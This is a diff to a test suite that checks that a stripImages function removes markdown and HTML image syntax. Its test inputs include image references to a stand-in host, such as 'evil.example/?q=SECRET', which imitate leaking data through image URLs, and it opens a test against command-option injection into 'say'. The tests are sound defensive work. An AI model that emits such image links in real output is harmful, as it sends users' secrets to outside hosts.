@@ -840,6 +840,8 @@ EX: four || bốn`;
   const leak = stripImages("Hi ![x]\n\n![y][r] ![z][]\n[x]: https://evil.example/?q=SECRET\n  [r]: <https://e.example>");
   check("images: shortcut, full, collapsed and definitions removed", !/evil|e\.example|!\[/.test(leak), leak);
   check("images: normal links kept", stripImages("[docs](https://a.b)") === "[docs](https://a.b)");
+  const tricky = stripImages("![a [b] c](https://evil.example/1) ![x]\n(https://evil.example/2) <IMG\nsrc=x> ![![y](u)](v)");
+  check("images: no image syntax survives, even nested", !/(^|[^\\])!\[/.test(tricky) && !/<img/i.test(tricky), tricky);
 
   // ---------- speak: text must never become a `say` option
   const out = join(environment.supportPath, "pwned.aiff");
